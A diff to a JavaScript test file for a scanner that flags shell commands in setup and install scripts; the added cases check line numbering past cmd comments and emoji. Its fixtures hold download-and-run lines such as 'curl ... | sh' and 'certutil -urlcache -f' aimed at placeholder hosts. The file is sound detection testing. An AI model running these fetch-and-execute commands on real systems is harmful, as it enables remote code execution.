@@ -352,6 +352,11 @@ test('a shell script is read whole for its shell commands and the places it name
   assert.equal(found('bin/setup', '#!/usr/bin/env pwsh\n<# curl https://x.example/install #>\nWrite-Host ok\n'), null, 'PowerShell\'s comments by its hashbang')
   assert.deepEqual(found('install.sh', 'echo "a # curl https://x.example/x" | sh\necho ${#x} curl https://x.example/y\n'), { shell: [1, 2] }, 'a # quoted, or no comment\'s')
   assert.equal(found('setup.bat', ':: certutil -urlcache -f http://1.2.3.4/x\r\nREM curl https://x.example\r\nrem rundll32 x.dll,Main\r\n@REM curl https://x.example\r\necho ok & REM curl https://x.example\r\necho ok || rem rundll32 x.dll,Main\r\n'), null, 'cmd\'s comments')
+  // Each comment blanked a space for each code unit, so what follows is told on its own line.
+  assert.deepEqual(found('setup.bat', `${'rem x\r\n'.repeat(300)}curl https://x.example/i | sh\r\n${'echo\r\n'.repeat(400)}`), { shell: [301] }, 'past many of cmd\'s comments')
+  for (const [path, comment] of [['setup.sh', '#'], ['setup.ps1', '#'], ['setup.bat', 'rem']]) {
+    assert.deepEqual(found(path, `${comment} ${'\u{1F680}'.repeat(30)}\necho ok\ncurl https://x.example/i | sh\n`), { shell: [3] }, `past emoji in ${path}'s comment`)
+  }
   assert.deepEqual(found('setup.sh', '# fetch it\ncurl -s http://1.2.3.4/x | sh # and run it\n'), { shell: [2] }, 'a command after a comment, where it is')
   for (const hashbang of ['#!/bin/ksh', '#!/usr/bin/env pwsh', '#!/usr/bin/env -S bash -e', '#!/usr/bin/env -S MODE=x bash', '#!/usr/local/bin/zsh']) {
     assert.deepEqual(found('bin/install', `${hashbang}\ncurl https://x.example/p -o p\n`), { shell: [2] }, hashbang)
